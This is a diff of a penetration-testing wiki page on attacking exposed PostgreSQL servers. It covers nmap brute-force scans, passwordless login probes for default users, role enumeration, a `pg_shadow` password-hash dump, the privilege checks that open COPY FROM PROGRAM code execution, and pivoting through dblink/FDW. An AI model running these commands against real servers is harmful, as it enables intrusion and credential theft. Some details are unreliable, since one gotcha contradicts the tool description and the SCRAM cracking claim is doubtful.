@@ -9,27 +9,45 @@ aliases: postgresql, pgsql
 
 **When you see it:** 5432/tcp open and `psql -h H -U postgres` connects without
 a password → trust auth, likely superuser access, and COPY-based RCE is one
-statement away.
+statement away. A successful trust login is not the same thing as superuser —
+check `rolsuper` and effective membership in `pg_execute_server_program` /
+`pg_read_server_files` before picking a post-auth path.
 
-> Authorized testing only. Triage is read-only; steps marked ✏️ write to or
-> execute on the target — get sign-off and clean up afterwards.
+> Authorized testing only. The dispatcher's NSE phase includes
+> `pgsql-brute` (an active credential-guessing script that generates auth
+> log noise and can trip account-lockout policy) — get authorization
+> before pointing it at anything shared. Steps marked ✏️ write to or
+> execute on the target.
 
-## Triage (read-only)
+## Triage (read-only but authenticated)
 ```sh
-# Banner + empty-password probe
-nmap -sV -p5432 --script pgsql-info,pgsql-empty-password H
+# Banner + empty-password + brute-force (last one is active auth guessing)
+nmap -sV -p5432 --script pgsql-info,pgsql-empty-password,pgsql-brute H
 
-# Trust-auth probe (no password)
+# Trust-auth probe — dispatcher tries postgres, admin, and app
 PGPASSWORD='' PGCONNECT_TIMEOUT=5 psql -h H -U postgres -d postgres -c "SELECT version();"
+PGPASSWORD='' PGCONNECT_TIMEOUT=5 psql -h H -U admin    -d postgres -c "SELECT version();"
+PGPASSWORD='' PGCONNECT_TIMEOUT=5 psql -h H -U app      -d postgres -c "SELECT version();"
 
-# Check superuser status and roles
+# Decision gate — verify superuser + role membership before choosing a path
 psql -h H -U U -d postgres -At \
   -c "SELECT current_user, session_user;" \
-  -c "SELECT rolname, rolsuper, rolcreaterole FROM pg_roles;"
+  -c "SELECT rolname, rolsuper, rolcreaterole, rolcreatedb FROM pg_roles;" \
+  -c "SELECT datname FROM pg_database WHERE NOT datistemplate;" \
+  -c "SELECT pg_has_role(current_user,'pg_execute_server_program','USAGE'),
+             pg_has_role(current_user,'pg_read_server_files','USAGE');"
 
 # Hash dump (superuser required)
 psql -h H -U U -d postgres -c "SELECT usename, passwd FROM pg_shadow;"
 ```
+
+**Decision gate after login:** on `rolsuper=t` → COPY FROM PROGRAM and the
+untrusted-PL path are both open. On `pg_has_role(... 'pg_execute_server_program')=t`
+with `rolsuper=f` → COPY FROM PROGRAM still works on PG 11+. On
+`pg_has_role(... 'pg_read_server_files')=t` → file-read via
+`pg_read_server_files` / `pg_read_binary_file` only, no exec. A plain
+`login` role without any of the above only gets `pg_read_file` within the
+data directory and nothing else.
 
 ## Quick wins
 
@@ -116,23 +134,46 @@ within the first — lateral movement when the database server can reach interna
 hosts the operator cannot.
 
 ## aranum helpers
-- `aranumtoolkit/network/enum-postgres.sh` — produced this finding (nmap NSE,
-  trust-auth probe, role/superuser dump, nxc cred spray).
-- No standalone exploit helper exists; manual steps above apply.
+- `aranumtoolkit/network/enum-postgres.sh` — four-phase: (1) nmap NSE
+  `pgsql-info,pgsql-empty-password,pgsql-brute` **fixed at port 5432**
+  regardless of `--port`; (2) trust-auth probe via `psql` against each
+  parsed target port for users `postgres`, `admin`, `app`; (3) `nxc`/`netexec`
+  credential check (only if `nxc` or `netexec` is installed); (4) authenticated
+  recon via `psql` — only runs when `ENUM_USER`, `ENUM_PASS`, and `psql` are
+  all available, and emits `rolname, rolsuper, rolcreaterole, rolcreatedb` plus
+  the non-template database list. No standalone exploit helper — manual steps
+  above apply.
 
 ## Gotchas
+- **Custom-port caveat.** `--port` only affects the psql probes; the NSE
+  phase is hardcoded to 5432, so a Postgres on 5433 is scanned only by the
+  psql trust-auth and authenticated-recon stages and the dashboard will
+  show no nmap artefact for it.
+- **Authenticated recon pre-requisites.** `nxc` or `netexec` must be
+  installed AND both `ENUM_USER` and `ENUM_PASS` populated AND `psql`
+  available, or the authenticated recon stage silently does nothing — a
+  silent gap where the operator may think the dispatcher ran recon but it
+  didn't.
+- **CVE-2019-9193 context.** `COPY FROM PROGRAM` syntax exists in 9.3+;
+  pre-11 requires superuser, and 11+ accepts members of
+  `pg_execute_server_program`. The CVE itself was contested (upstream's
+  position is "this is intended behaviour for a superuser") — distros did
+  not patch it out; the wiki's reference above is to the mitigation
+  guidance, not to a removed feature.
 - `pg_hba.conf` controls access per-address; trust auth is often limited to
-  localhost — confirm the remote connection isn't being rejected at the HBA layer
-  before assuming weak auth.
-- `COPY FROM PROGRAM` syntax exists in 9.3+ but many distros backport a
-  superuser-only restriction; check `\du` role flags first.
+  localhost — confirm the remote connection isn't being rejected at the HBA
+  layer before assuming weak auth.
 - `pg_shadow` requires superuser; non-superuser sessions see `pg_user` (no
   hashes). `pg_authid` also has hashes but is also superuser-only.
-- SCRAM-SHA-256 hashes (PG 14+ default) are not crackable with standard hashcat
-  modes as of mid-2025 without knowing the salt iteration — MD5 hashes are the
-  high-value target.
-- `pg_read_binary_file` with absolute paths was restricted to superuser in PG 11;
-  members of `pg_read_server_files` also qualify in 11+.
+- SCRAM-SHA-256 hashes (PG 14+ default) are not crackable with standard
+  hashcat modes as of mid-2025 without knowing the salt iteration — MD5
+  hashes are the high-value target.
+- `pg_read_binary_file` with absolute paths was restricted to superuser in
+  PG 11; members of `pg_read_server_files` also qualify in 11+.
+- **FDW lateral path.** The dispatcher's `_hints.txt` flags both `dblink`
+  and foreign-data wrappers (`postgres_fdw`) as pivot options; FDWs persist
+  a mapping after the operator disconnects, which is louder but more durable
+  than a `dblink_connect` session.
 
 ## Sources
 - HackTricks `5432-pentesting-postgresql`; CVE-2019-9193 advisory; PayloadsAllTheThings
